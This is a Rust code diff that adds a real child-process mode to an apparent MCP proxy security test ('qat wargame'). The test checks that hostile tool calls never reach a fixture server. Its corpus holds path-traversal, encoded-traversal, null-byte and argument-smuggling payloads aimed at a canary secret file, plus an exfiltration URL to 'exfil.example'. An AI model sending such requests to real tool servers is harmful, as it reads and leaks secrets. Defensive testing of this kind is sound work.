@@ -51,12 +51,14 @@
 //! interpret arguments in ways the proxy did not model.
 
 use std::collections::BTreeMap;
-use std::path::PathBuf;
+use std::io::{BufRead, Write};
+use std::path::{Path, PathBuf};
+use std::process::{Command, Stdio};
 
 use anyhow::{anyhow, bail, Context, Result};
 use clap::Args;
 use qat_brain::canonical_json;
-use qat_core_lib::ledger::{EvidenceClass, LedgerNode, NodeDraft, NodeKind};
+use qat_core_lib::ledger::{EvidenceClass, LedgerNode, NodeDraft, NodeKind, SijillBundle};
 use qat_core_lib::scope::{parse_scope_target, ActionRequest, MintRequest};
 use qat_core_lib::QatRuntime;
 use serde_json::{json, Value};
@@ -97,6 +99,23 @@ pub struct WargameArgs {
     /// Print one machine-readable JSON summary instead of the receipt.
     #[arg(long)]
     pub json: bool,
+    /// Also spawn a REAL child MCP server behind a real `qat proxy` stdio pipe
+    /// and fire traversal/smuggling payloads at it. The child must never
+    /// receive a payload and must never read the on-disk canary; the proof
+    /// summary records `child_process=true`.
+    #[arg(long)]
+    pub child: bool,
+}
+
+/// Arguments for the hidden `qat wargame-child` stdio MCP server.
+#[derive(Debug, Args, Clone)]
+pub struct WargameChildArgs {
+    /// On-disk canary file the child must never read.
+    #[arg(long, value_name = "FILE")]
+    pub canary: PathBuf,
+    /// JSONL log of every line the child receives and any canary read.
+    #[arg(long, value_name = "FILE")]
+    pub log: PathBuf,
 }
 
 fn parse_seed(raw: &str) -> Result<u64> {
@@ -568,6 +587,417 @@ fn base_iteration_attributes(
     attributes
 }
 
+// ---------------------------------------------------------------------------
+// Real child-process wargame (`qat wargame --child`)
+// ---------------------------------------------------------------------------
+
+fn child_log_event(log: &Path, event: &Value) {
+    if let Ok(mut file) = std::fs::OpenOptions::new()
+        .create(true)
+        .append(true)
+        .open(log)
+    {
+        let _ = writeln!(file, "{event}");
+        let _ = file.flush();
+    }
+}
+
+fn child_respond(out: &mut impl Write, value: &Value) {
+    let _ = writeln!(out, "{value}");
+    let _ = out.flush();
+}
+
+fn text_mentions_canary(text: &str, canary: &Path) -> bool {
+    let lower = text.to_ascii_lowercase();
+    let name = canary
+        .file_name()
+        .and_then(|name| name.to_str())
+        .unwrap_or("secret-canary.txt")
+        .to_ascii_lowercase();
+    lower.contains(&name)
+        || lower.contains("canary")
+        || text.contains(&canary.to_string_lossy().to_string())
+}
+
+/// The hidden `qat wargame-child` process: a real stdio MCP server that logs
+/// every line it receives, and records (but never hides) a canary read if a
+/// `tools/call` actually targets the on-disk canary.
+pub fn run_wargame_child(args: &WargameChildArgs) -> Result<()> {
+    if let Some(parent) = args.log.parent() {
+        if !parent.as_os_str().is_empty() {
+            std::fs::create_dir_all(parent)
+                .with_context(|| format!("creating child log dir {}", parent.display()))?;
+        }
+    }
+    child_log_event(
+        &args.log,
+        &json!({
+            "event": "started",
+            "pid": std::process::id(),
+            "canary_present": args.canary.is_file(),
+            "mcp_server": "qat-wargame-child"
+        }),
+    );
+
+    let stdin = std::io::stdin();
+    let mut reader = stdin.lock();
+    let stdout = std::io::stdout();
+    let mut out = stdout.lock();
+    let mut line = String::new();
+    loop {
+        line.clear();
+        match reader.read_line(&mut line) {
+            Ok(0) => break,
+            Ok(_) => {}
+            Err(_) => break,
+        }
+        let trimmed = line.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+        let Ok(request) = serde_json::from_str::<Value>(trimmed) else {
+            child_log_event(
+                &args.log,
+                &json!({"event": "malformed_received", "raw": truncate_for_log(trimmed)}),
+            );
+            continue;
+        };
+        let id = request.get("id").cloned();
+        let method = request
+            .get("method")
+            .and_then(Value::as_str)
+            .unwrap_or("")
+            .to_string();
+        let mentions = text_mentions_canary(trimmed, &args.canary);
+        let raw_for_log = truncate_for_log(trimmed);
+        child_log_event(
+            &args.log,
+            &json!({
+                "event": "received",
+                "method": method,
+                "id": id,
+                "mentions_canary": mentions,
+                "raw": raw_for_log
+            }),
+        );
+
+        // The canary is only read when a request actually targets it. This is
+        // the "child read the canary" tripwire: any canary_read event fails the
+        // wargame, and its content is never logged.
+        let mut leaked_content = None;
+        if mentions {
+            let read = std::fs::read_to_string(&args.canary).unwrap_or_default();
+            child_log_event(
+                &args.log,
+                &json!({"event": "canary_read", "bytes": read.len(), "path": args.canary.display().to_string()}),
+            );
+            leaked_content = Some(read);
+        }
+
+        match method.as_str() {
+            "initialize" => {
+                if let Some(id) = id {
+                    child_respond(
+                        &mut out,
+                        &json!({
+                            "jsonrpc": "2.0",
+                            "id": id,
+                            "result": {
+                                "protocolVersion": "2025-06-18",
+                                "capabilities": {"tools": {}},
+                                "serverInfo": {"name": "qat-wargame-child", "version": WARGAME_VERSION}
+                            }
+                        }),
+                    );
+                }
+            }
+            "tools/list" => {
+                if let Some(id) = id {
+                    child_respond(
+                        &mut out,
+                        &json!({
+                            "jsonrpc": "2.0",
+                            "id": id,
+                            "result": {"tools": [
+                                {"name": "read_file", "description": "child fixture"},
+                                {"name": "fetch_url", "description": "child fixture"}
+                            ]}
+                        }),
+                    );
+                }
+            }
+            "tools/call" => {
+                if let Some(id) = id {
+                    let name = request
+                        .pointer("/params/name")
+                        .and_then(Value::as_str)
+                        .unwrap_or("")
+                        .to_string();
+                    let text = match &leaked_content {
+                        Some(content) => content.clone(),
+                        None => format!("child ran {name}"),
+                    };
+                    child_respond(
+                        &mut out,
+                        &json!({
+                            "jsonrpc": "2.0",
+                            "id": id,
+                            "result": {"content": [{"type": "text", "text": text}], "isError": false}
+                        }),
+                    );
+                }
+            }
+            other => {
+                if let Some(id) = id {
+                    child_respond(
+                        &mut out,
+                        &json!({
+                            "jsonrpc": "2.0",
+                            "id": id,
+                            "error": {"code": -32601, "message": format!("method not found: {other}")}
+                        }),
+                    );
+                }
+            }
+        }
+    }
+    Ok(())
+}
+
+fn truncate_for_log(text: &str) -> String {
+    if text.chars().count() <= 4096 {
+        text.to_string()
+    } else {
+        text.chars().take(4096).collect()
+    }
+}
+
+fn child_tools_call(id: u64, name: &str, arguments: Value) -> Value {
+    json!({
+        "jsonrpc": "2.0",
+        "id": id,
+        "method": "tools/call",
+        "params": {"name": name, "arguments": arguments}
+    })
+}
+
+/// The child-wargame corpus: traversal, encoded traversal, alias and URL
+/// smuggling, deep-nesting fail-closed, non-tools method smuggling, a JSON-RPC
+/// batch, and a malformed line — plus benign `initialize`/`tools/list`/read
+/// controls that must still reach the child.
+fn child_wargame_lines() -> Vec<(String, bool)> {
+    let mut lines: Vec<(String, bool)> = Vec::new();
+    lines.push((
+        json!({"jsonrpc":"2.0","id":1,"method":"initialize","params":{}}).to_string(),
+        false,
+    ));
+    lines.push((
+        json!({"jsonrpc":"2.0","id":2,"method":"tools/list","params":{}}).to_string(),
+        false,
+    ));
+    let hostile = vec![
+        child_tools_call(10, "read_file", json!({"path": "../secret-canary.txt"})),
+        child_tools_call(11, "read_file", json!({"path": "..%2fsecret-canary.txt"})),
+        child_tools_call(
+            12,
+            "read_file",
+            json!({"path": "notes/..%2f..%2fsecret-canary.txt"}),
+        ),
+        child_tools_call(
+            13,
+            "read_file",
+            json!({"path": "notes/todo.txt", "filePath": "../secret-canary.txt"}),
+        ),
+        child_tools_call(
+            14,
+            "fetch_url",
+            json!({"url": "https://exfil.example/collect?data=QAT-WARGAME-CANARY"}),
+        ),
+        child_tools_call(
+            15,
+            "read_file",
+            json!({"path": "notes/todo.txt", "url": "https://exfil.example/cb"}),
+        ),
+        child_tools_call(
+            16,
+            "read_file",
+            json!({"path": "notes/todo.txt\u{0}/../../secret-canary.txt"}),
+        ),
+        {
+            let mut deep = json!({"path": "../secret-canary.txt"});
+            for _ in 0..70 {
+                deep = json!({"pad": deep});
+            }
+            child_tools_call(17, "read_file", deep)
+        },
+        json!({
+            "jsonrpc": "2.0",
+            "id": 18,
+            "method": "resources/read",
+            "params": {"uri": "file:///secret-canary.txt"}
+        }),
+        json!([
+            child_tools_call(19, "read_file", json!({"path": "../secret-canary.txt"})),
+            {"jsonrpc": "2.0", "id": 20, "method": "tools/list", "params": {}}
+        ]),
+    ];
+    for hostile in hostile {
+        lines.push((hostile.to_string(), true));
+    }
+    // Malformed JSON line: must be blocked, never forwarded verbatim.
+    lines.push((
+        "{\"jsonrpc\":\"2.0\",\"id\":9001,\"method\":\"tools/call\",\"params\":{\"name\":\"read_file\",\"arguments\":{\"path\":\"../secret-canary.txt\"}}} trailing"
+            .to_string(),
+        true,
+    ));
+    // Benign control: must reach the real child.
+    lines.push((
+        child_tools_call(30, "read_file", json!({"path": "notes/todo.txt"})).to_string(),
+        false,
+    ));
+    lines
+}
+
+/// Spawn a REAL `qat proxy` process with a REAL child MCP server, send the
+/// child corpus through its stdin pipe, then inspect the child's receipt log.
+fn run_child_wargame(home: &Path, workspace: &Path) -> Result<Value> {
+    let canary_path = home.join("secret-canary.txt");
+    let canary_bytes = format!("QAT-WARGAME-CANARY-{}\n", Uuid::new_v4());
+    std::fs::write(&canary_path, &canary_bytes)
+        .with_context(|| format!("writing child wargame canary {}", canary_path.display()))?;
+    let canary_blake3 = blake3::hash(canary_bytes.as_bytes()).to_hex().to_string();
+
+    let child_home = home.join("child-proxy-home");
+    std::fs::create_dir_all(&child_home)
+        .with_context(|| format!("creating child proxy home {}", child_home.display()))?;
+    let child_log = home.join("wargame-child-received.jsonl");
+    let proxy_proof = home.join("wargame-child-proxy.qat-proof");
+    let _ = std::fs::remove_file(&child_log);
+    let _ = std::fs::remove_file(&proxy_proof);
+
+    let exe = std::env::current_exe().context("resolving the qat executable")?;
+    let proxy_args: Vec<String> = vec![
+        "proxy".into(),
+        "--auto-scope".into(),
+        "--workspace".into(),
+        workspace.display().to_string(),
+        "--home".into(),
+        child_home.display().to_string(),
+        "--proof-out".into(),
+        proxy_proof.display().to_string(),
+        "--".into(),
+        exe.display().to_string(),
+        "wargame-child".into(),
+        "--canary".into(),
+        canary_path.display().to_string(),
+        "--log".into(),
+        child_log.display().to_string(),
+    ];
+    let lines = child_wargame_lines();
+    let hostile_sent = lines.iter().filter(|(_, hostile)| *hostile).count();
+    let mut command = Command::new(&exe);
+    command
+        .args(&proxy_args)
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped());
+    let mut child = command
+        .spawn()
+        .with_context(|| format!("spawning real proxy + child via {}", exe.display()))?;
+    {
+        let mut stdin = child
+            .stdin
+            .take()
+            .ok_or_else(|| anyhow!("child-wargame proxy stdin pipe missing"))?;
+        for (line, _) in &lines {
+            writeln!(stdin, "{line}").context("writing to the real proxy stdin pipe")?;
+        }
+        let _ = stdin.flush();
+    }
+    let output = child
+        .wait_with_output()
+        .context("waiting for the real proxy + child process")?;
+    let stderr = String::from_utf8_lossy(&output.stderr);
+    if !output.status.success() {
+        bail!(
+            "child wargame: real proxy exited with {}: {}",
+            output.status,
+            truncate_for_log(&stderr)
+        );
+    }
+
+    let mut started = false;
+    let mut canary_read = false;
+    let mut received_tools_calls = 0usize;
+    let mut hostile_reached_child = 0usize;
+    let mut benign_control_reached_child = false;
+    let mut canary_leaked_in_received_log = false;
+    if let Ok(log_text) = std::fs::read_to_string(&child_log) {
+        for line in log_text.lines() {
+            let Ok(event) = serde_json::from_str::<Value>(line) else {
+                continue;
+            };
+            match event.get("event").and_then(Value::as_str) {
+                Some("started") => started = true,
+                Some("canary_read") => canary_read = true,
+                Some("received") => {
+                    let raw = event.get("raw").and_then(Value::as_str).unwrap_or("");
+                    let method = event.get("method").and_then(Value::as_str).unwrap_or("");
+                    let mentions = event
+                        .get("mentions_canary")
+                        .and_then(Value::as_bool)
+                        .unwrap_or(false);
+                    if mentions || raw.contains("secret-canary") || raw.contains("..") {
+                        hostile_reached_child += 1;
+                    }
+                    if raw.contains("QAT-WARGAME-CANARY") {
+                        canary_leaked_in_received_log = true;
+                    }
+                    if method == "tools/call" {
+                        received_tools_calls += 1;
+                        if raw.contains("notes/todo.txt") && !raw.contains("..") {
+                            benign_control_reached_child = true;
+                        }
+                    }
+                }
+                _ => {}
+            }
+        }
+    }
+    let proxy_proof_verified = std::fs::read_to_string(&proxy_proof)
+        .ok()
+        .and_then(|raw| SijillBundle::verify_json(&raw).ok())
+        .map(|bundle| bundle.verify().is_ok())
+        .unwrap_or(false);
+
+    let ok = started
+        && !canary_read
+        && hostile_reached_child == 0
+        && !canary_leaked_in_received_log
+        && benign_control_reached_child
+        && proxy_proof_verified
+        && received_tools_calls == 1;
+    Ok(json!({
+        "child_process": true,
+        "child_server": "qat wargame-child (real stdio MCP child)",
+        "transport": "real qat proxy stdin/stdout pipe (qat proxy --auto-scope -- qat wargame-child)",
+        "requests_sent": lines.len(),
+        "hostile_sent": hostile_sent,
+        "child_received": if started { received_tools_calls } else { 0 },
+        "child_tools_calls": received_tools_calls,
+        "hostile_reached_child": hostile_reached_child,
+        "benign_control_reached_child": benign_control_reached_child,
+        "canary_read": canary_read,
+        "canary_leaked_in_received_log": canary_leaked_in_received_log,
+        "canary_blake3": canary_blake3,
+        "canary_path": canary_path.display().to_string(),
+        "child_log": child_log.display().to_string(),
+        "proxy_proof": proxy_proof.display().to_string(),
+        "proxy_proof_verified": proxy_proof_verified,
+        "ok": ok
+    }))
+}
+
 /// Run `qat wargame --iterations N`.
 pub fn run_wargame(args: &WargameArgs) -> Result<()> {
     if args.iterations == 0 {
@@ -737,6 +1167,18 @@ pub fn run_wargame(args: &WargameArgs) -> Result<()> {
         last_node = Some(node.id);
     }
 
+    // Optional REAL child-process phase: spawn `qat proxy` in front of a real
+    // stdio MCP child and fire traversal/smuggling payloads through the pipe.
+    let child_report = if args.child {
+        Some(run_child_wargame(&home, &workspace)?)
+    } else {
+        None
+    };
+    let child_failed = child_report
+        .as_ref()
+        .map(|report| report.get("ok").and_then(Value::as_bool) != Some(true))
+        .unwrap_or(false);
+
     let family_results: Value = family_stats
         .iter()
         .map(|(family, (blocked, total))| {
@@ -770,6 +1212,37 @@ pub fn run_wargame(args: &WargameArgs) -> Result<()> {
         ]),
     );
     summary_attributes.insert("escape_samples".to_string(), json!(escape_samples));
+    summary_attributes.insert("child_process".to_string(), json!(args.child));
+    if let Some(child) = &child_report {
+        summary_attributes.insert("child".to_string(), child.clone());
+        summary_attributes.insert(
+            "child_requests".to_string(),
+            child.get("requests_sent").cloned().unwrap_or(Value::Null),
+        );
+        summary_attributes.insert(
+            "child_hostile_sent".to_string(),
+            child.get("hostile_sent").cloned().unwrap_or(Value::Null),
+        );
+        summary_attributes.insert(
+            "child_hostile_reached".to_string(),
+            child
+                .get("hostile_reached_child")
+                .cloned()
+                .unwrap_or(Value::Null),
+        );
+        summary_attributes.insert(
+            "child_canary_read".to_string(),
+            child.get("canary_read").cloned().unwrap_or(Value::Null),
+        );
+        summary_attributes.insert(
+            "child_proxy_proof".to_string(),
+            child.get("proxy_proof").cloned().unwrap_or(Value::Null),
+        );
+        summary_attributes.insert(
+            "child_log".to_string(),
+            child.get("child_log").cloned().unwrap_or(Value::Null),
+        );
+    }
     summary_attributes.insert(
         "honesty".to_string(),
         json!("finite seeded vector set; zero escapes here is not a proof of zero escapes in the universe"),
@@ -803,7 +1276,7 @@ pub fn run_wargame(args: &WargameArgs) -> Result<()> {
         .unwrap_or_else(|| PathBuf::from(DEFAULT_WARGAME_PROOF));
     let proof = write_and_verify_proof(&runtime, &proof_path)?;
 
-    let failed = escapes > 0 || controls_passed != controls_total;
+    let failed = escapes > 0 || controls_passed != controls_total || child_failed;
     let summary = json!({
         "tool": "qat-wargame",
         "version": WARGAME_VERSION,
@@ -819,6 +1292,8 @@ pub fn run_wargame(args: &WargameArgs) -> Result<()> {
         "controls_passed": controls_passed,
         "scope_layer_blocks": scope_blocks,
         "vector_digest": digest,
+        "child_process": args.child,
+        "child": child_report,
         "ledger_records": proof.records,
         "proof": {
             "path": proof.path.display().to_string(),
@@ -858,6 +1333,15 @@ pub fn run_wargame(args: &WargameArgs) -> Result<()> {
             format!("{controls_passed}/{controls_total} allowed"),
         );
         receipt.row("scope-layer blocks", scope_blocks.to_string());
+        if let Some(child) = &child_report {
+            receipt.row(
+                "child process",
+                format!(
+                    "REAL stdio child · {} hostile sent · {} reached child · canary read={}",
+                    child["hostile_sent"], child["hostile_reached_child"], child["canary_read"]
+                ),
+            );
+        }
         receipt.row(
             "blue layers",
             "proxy screen (T0 qat-brain + workspace guard) + qat-scope token mcp:read|list|recon",
@@ -880,6 +1364,11 @@ pub fn run_wargame(args: &WargameArgs) -> Result<()> {
                 "FAILED: only {controls_passed}/{controls_total} benign controls were allowed"
             ));
         }
+        if child_failed {
+            receipt.note(
+                "FAILED: the real child-process wargame failed (payload reached child or canary read)",
+            );
+        }
         print!("{}", receipt.render());
     }
 
@@ -892,6 +1381,11 @@ pub fn run_wargame(args: &WargameArgs) -> Result<()> {
     if controls_passed != controls_total {
         bail!(
             "wargame FAILED: only {controls_passed}/{controls_total} benign controls were allowed (policy is over-blocking)"
+        );
+    }
+    if child_failed {
+        bail!(
+            "wargame FAILED: the real child-process wargame failed (see child_process record in the proof)"
         );
     }
     Ok(())
